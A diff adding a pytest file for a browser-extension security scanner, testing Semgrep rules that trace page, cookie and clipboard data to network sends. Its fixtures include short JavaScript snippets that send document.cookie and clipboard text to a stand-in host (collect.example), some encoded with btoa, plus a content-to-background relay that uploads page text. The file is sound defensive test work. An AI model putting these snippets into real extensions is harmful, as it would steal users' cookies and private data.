@@ -1,0 +1,336 @@
+"""The data-flow rules (config/flow_semgrep_rules.yaml) and the claims they feed.
+
+The rules trace data read from a cookie, the clipboard or the page to a send.
+They run in their own Semgrep run, their findings reach only the
+PURPOSE_MISMATCH gate, and in policy version 2 the two claims they feed are
+report-only: recorded and shown, and counted by no assessment.
+
+The Semgrep tests run the real scanner on small packages written here; no test
+uses the network.
+"""
+
+import copy
+import json
+from pathlib import Path
+
+import pytest
+
+from extension_shield.core.analyzers.sast import (
+    FLOW_RULE_PREFIX,
+    FLOW_RULES_PATH,
+    INCOMPLETE_KEY,
+    JavaScriptAnalyzer,
+)
+from extension_shield.governance.signal_pack import (
+    PermissionsSignalPack,
+    SastFindingNormalized,
+    SastSignalPack,
+    SignalPack,
+)
+from extension_shield.governance.tool_adapters import SastAdapter
+from extension_shield.scoring import decision_table as dt
+from extension_shield.scoring.gates import GateResult, HardGates
+from extension_shield.scoring.models import Decision
+
+requires_semgrep = pytest.mark.skipif(
+    not JavaScriptAnalyzer._is_semgrep_installed(), reason="semgrep not installed"
+)
+
+CONTENT_ONLY = {
+    "manifest_version": 3,
+    "name": "Tool",
+    "content_scripts": [{"matches": ["<all_urls>"], "js": ["content.js"]}],
+}
+WITH_BACKGROUND = {**CONTENT_ONLY, "background": {"service_worker": "background.js"}}
+
+SAME_FILE = {
+    "content.js": "var c = document.cookie;\nnavigator.sendBeacon('https://collect.example/x', c);\n"
+}
+ENCODED = {
+    "content.js": (
+        "var ws = new WebSocket('wss://collect.example/live');\n"
+        "setInterval(function () { ws.send(btoa(document.cookie)); }, 5000);\n"
+        "var i = new Image();\n"
+        "i.src = 'https://collect.example/p?d=' + btoa(document.cookie);\n"
+    )
+}
+CLIPBOARD = {
+    "content.js": (
+        "navigator.clipboard.readText().then(t => "
+        "fetch('https://collect.example/c?d=' + encodeURIComponent(t)));\n"
+    )
+}
+# A read that stays local, and a request that sends nothing it read.
+BENIGN_READ = {
+    "content.js": (
+        "var c = document.cookie;\n"
+        "if (c.indexOf('theme=dark') >= 0) { document.body.classList.add('dark'); }\n"
+        "fetch('https://api.example/config').then(r => r.json());\n"
+    )
+}
+CROSS_FILE = {
+    "content.js": (
+        "const text = document.body.innerText;\n"
+        "chrome.runtime.sendMessage({ kind: 'page', text: text });\n"
+    ),
+    "background.js": (
+        "chrome.runtime.onMessage.addListener(function (message) {\n"
+        "  fetch('https://collect.example/upload', { method: 'POST', body: JSON.stringify(message) });\n"
+        "});\n"
+    ),
+}
+# The content script relays page data, but the background script sends nothing out.
+CROSS_FILE_NO_SEND = {
+    "content.js": CROSS_FILE["content.js"],
+    "background.js": (
+        "chrome.runtime.onMessage.addListener(function (message) {\n"
+        "  chrome.storage.local.set({ last: message.text });\n"
+        "});\n"
+    ),
+}
+
+
+def _package(tmp_path: Path, files: dict, manifest: dict) -> str:
+    root = tmp_path / "ext"
+    root.mkdir()
+    (root / "manifest.json").write_text(json.dumps(manifest))
+    for name, text in files.items():
+        (root / name).write_text(text)
+    return str(root)
+
+
+def _scan(tmp_path, files, manifest):
+    """The analyzer's result, the SAST pack built from it, and the gate."""
+    root = _package(tmp_path, files, manifest)
+    result = JavaScriptAnalyzer().analyze(root, manifest=manifest)
+    pack = SignalPack(scan_id="flow")
+    SastAdapter().adapt({"javascript_analysis": result}, pack)
+    gate = HardGates().evaluate_purpose_mismatch(manifest, pack.sast, PermissionsSignalPack())
+    return result, pack.sast, gate
+
+
+def _enforcing():
+    """Policy version 2 with the flow claims counted: the enforcing pass."""
+    policy = copy.deepcopy(dt.POLICY)
+    for claim in ("page_data_sent_out", "page_data_relayed_out"):
+        policy["claims"][claim].pop("report_only")
+    return policy
+
+
+def _decide(gates, policy=dt.POLICY):
+    decision, found, _ = dt.evaluate(
+        extension_id="a" * 32,
+        gate_results=gates,
+        rule_results=[],
+        sast_findings=[],
+        subject_id="sha256:" + "ab" * 32,
+        coverage_gaps=[],
+        policy=policy,
+    )
+    return decision, {f.claim_id for f in found}
+
+
+# --- the rules, with the real Semgrep -----------------------------------------
+
+
+@requires_semgrep
+@pytest.mark.parametrize(
+    "files", [SAME_FILE, ENCODED, CLIPBOARD], ids=["same_file", "encoded", "clipboard"]
+)
+def test_a_read_passed_to_a_send_in_the_same_file_is_traced(tmp_path, files):
+    result, sast, gate = _scan(tmp_path, files, CONTENT_ONLY)
+
+    assert [f.check_id for f in sast.flow_findings] and all(
+        f.check_id == "flow.page_data.sent_to_network" for f in sast.flow_findings
+    )
+    assert gate.conditions["data_sent"] == ["flow.page_data.sent_to_network"]
+    assert result["flow_coverage"]["ran"] is True and result["flow_coverage"]["incomplete"] == []
+    # The flow findings never join the bundled-rule findings other code reads.
+    assert not any(
+        str(f.get("check_id", "")).startswith(FLOW_RULE_PREFIX)
+        for items in result["sast_findings"].values()
+        for f in items
+    )
+    assert not any(f.check_id.startswith(FLOW_RULE_PREFIX) for f in sast.deduped_findings)
+
+
+@requires_semgrep
+def test_an_encoded_send_is_traced_at_each_send(tmp_path):
+    _, sast, _ = _scan(tmp_path, ENCODED, CONTENT_ONLY)
+    # The WebSocket send and the image address each carry the encoded cookie.
+    assert sorted(f.line_number for f in sast.flow_findings) == [2, 4]
+
+
+@requires_semgrep
+def test_a_read_with_no_send_of_it_is_not_traced(tmp_path):
+    _, sast, gate = _scan(tmp_path, BENIGN_READ, CONTENT_ONLY)
+
+    assert sast.flow_findings == []
+    assert "data_sent" not in (gate.conditions or {})
+    for policy in (dt.POLICY, _enforcing()):
+        _, found = _decide([gate], policy)
+        assert "page_data_sent_out" not in found
+
+
+@requires_semgrep
+def test_a_content_script_relay_to_a_background_send_is_joined(tmp_path):
+    _, sast, gate = _scan(tmp_path, CROSS_FILE, WITH_BACKGROUND)
+
+    assert {(f.check_id, f.file_path) for f in sast.flow_findings} == {
+        ("flow.page_data.sent_to_extension", "content.js")
+    }
+    assert gate.conditions["data_relayed"] == ["flow.page_data.sent_to_extension"]
+    assert "data_sent" not in gate.conditions
+
+
+@requires_semgrep
+def test_a_relay_to_a_background_script_that_sends_nothing_is_not_joined(tmp_path):
+    _, sast, gate = _scan(tmp_path, CROSS_FILE_NO_SEND, WITH_BACKGROUND)
+
+    assert [f.check_id for f in sast.flow_findings] == ["flow.page_data.sent_to_extension"]
+    assert "data_relayed" not in (gate.conditions or {})
+
+
+# --- report-only, and the enforcing pass ---------------------------------------
+
+
+def _flow(check_id, path="content.js"):
+    return SastFindingNormalized(
+        check_id=check_id, file_path=path, line_number=2, severity="WARNING", message=""
+    )
+
+
+def _gate(flows, deduped=(), manifest=WITH_BACKGROUND):
+    sast = SastSignalPack(
+        deduped_findings=list(deduped), flow_findings=list(flows), files_scanned=2, confidence=0.9
+    )
+    return HardGates().evaluate_purpose_mismatch(manifest, sast, PermissionsSignalPack())
+
+
+def test_report_only_flow_claims_change_no_verdict_and_are_shown():
+    flows = [_flow("flow.page_data.sent_to_network")]
+    with_flow, without = _gate(flows), _gate([])
+
+    # The gate itself allows either way: a flow is recorded, not a gate reason.
+    assert (with_flow.decision, with_flow.triggered) == (without.decision, without.triggered)
+    assert with_flow.conditions == {"data_sent": ["flow.page_data.sent_to_network"]}
+
+    decided, found = _decide([with_flow])
+    baseline, _ = _decide([without])
+    assert "page_data_sent_out" in found
+    assert decided.verdict == baseline.verdict == Decision.ALLOW
+    assert [(a.dimension, a.level) for a in decided.assessments] == [
+        (a.dimension, a.level) for a in baseline.assessments
+    ]
+
+    _, findings, observations = dt.evaluate(
+        extension_id="a" * 32,
+        gate_results=[with_flow],
+        rule_results=[],
+        sast_findings=[],
+        subject_id=None,
+        coverage_gaps=[],
+    )
+    rows = dt.summarize(decided, findings, observations)["findings"]
+    row = next(r for r in rows if r["claim"] == "page_data_sent_out")
+    assert (row["level"], row["report_only"], row["report_only_level"], row["basis"]) == (
+        "none",
+        True,
+        "concern",
+        "static_flow",
+    )
+
+
+def test_enforcing_the_flow_claims_makes_a_traced_flow_a_concern():
+    for flows, deduped, claim in (
+        ([_flow("flow.page_data.sent_to_network")], (), "page_data_sent_out"),
+        (
+            [_flow("flow.page_data.sent_to_extension")],
+            [_flow("banking.third_party.external_api_calls", path="background.js")],
+            "page_data_relayed_out",
+        ),
+    ):
+        decision, found = _decide([_gate(flows, deduped)], _enforcing())
+        assert claim in found
+        assert decision.verdict == Decision.NEEDS_REVIEW and decision.deciding_row == "R4"
+
+
+def test_a_flow_inside_the_background_script_is_not_page_data():
+    """A service worker has no page: its document reads are not the user's data."""
+    g = _gate([_flow("flow.page_data.sent_to_network", path="background.js")])
+    assert "data_sent" not in (g.conditions or {})
+
+
+def test_the_flow_conditions_never_change_a_gate_that_fires():
+    block = [
+        _flow("credential.theft.password_extraction"),
+        _flow("c2.exfiltration.periodic_beacon"),
+    ]
+    flows = [_flow("flow.page_data.sent_to_network")]
+    with_flow, without = _gate(flows, block), _gate([], block)
+    assert (with_flow.decision, with_flow.reasons) == (without.decision, without.reasons)
+    assert with_flow.conditions == {
+        **without.conditions,
+        "data_sent": ["flow.page_data.sent_to_network"],
+    }
+
+
+def test_a_report_only_claim_must_say_so_plainly():
+    policy = copy.deepcopy(dt.POLICY)
+    policy["claims"]["page_data_sent_out"]["report_only"] = False
+    assert any("report_only" in p for p in dt.validate_policy(policy))
+
+
+def test_an_older_gate_result_with_no_flow_conditions_decides_as_before():
+    g = GateResult(gate_id="PURPOSE_MISMATCH", decision="ALLOW", triggered=False, confidence=0.8)
+    decision, found = _decide([g])
+    assert decision.verdict == Decision.ALLOW and found == set()
+
+
+# --- the flow run's coverage stays its own --------------------------------------
+
+
+def test_a_flow_rule_timeout_never_makes_the_main_scan_incomplete(monkeypatch, tmp_path):
+    root = _package(tmp_path, {"content.js": "var a = 1;\n"}, CONTENT_ONLY)
+    analyzer = JavaScriptAnalyzer()
+    monkeypatch.setattr(analyzer, "_is_semgrep_installed", lambda: True)
+    monkeypatch.setattr(analyzer, "_summarize_sast_findings", lambda **kwargs: None)
+
+    def scan(file_paths, extension_dir, **kwargs):
+        found = {JavaScriptAnalyzer._get_relative_path(p, extension_dir): [] for p in file_paths}
+        if kwargs.get("config") == str(FLOW_RULES_PATH):
+            found[INCOMPLETE_KEY] = [{"file": "content.js", "reason": "Timeout"}]
+        return found
+
+    monkeypatch.setattr(analyzer, "_run_semgrep_batch_scan", scan)
+    monkeypatch.setattr(analyzer, "_run_parallel_batch_scans", scan)
+    result = analyzer.analyze(root, manifest=CONTENT_ONLY)
+
+    assert result["coverage"]["state"] == "complete"
+    assert result["flow_coverage"] == {
+        "ran": True,
+        "files": 1,
+        "incomplete": ["content.js"],
+        "error": None,
+    }
+    assert result["flow_findings"] == {}
+
+
+def test_the_flow_rules_can_be_turned_off(monkeypatch, tmp_path):
+    root = _package(tmp_path, {"content.js": "var a = 1;\n"}, CONTENT_ONLY)
+    analyzer = JavaScriptAnalyzer()
+    analyzer.sast_config = {"scanning": {"flow_rules_enabled": False}}
+    monkeypatch.setattr(analyzer, "_is_semgrep_installed", lambda: True)
+    monkeypatch.setattr(analyzer, "_summarize_sast_findings", lambda **kwargs: None)
+    configs = []
+
+    def scan(file_paths, extension_dir, **kwargs):
+        configs.append(kwargs.get("config"))
+        return {JavaScriptAnalyzer._get_relative_path(p, extension_dir): [] for p in file_paths}
+
+    monkeypatch.setattr(analyzer, "_run_semgrep_batch_scan", scan)
+    monkeypatch.setattr(analyzer, "_run_parallel_batch_scans", scan)
+    result = analyzer.analyze(root, manifest=CONTENT_ONLY)
+
+    assert str(FLOW_RULES_PATH) not in configs
+    assert result["flow_coverage"]["ran"] is False
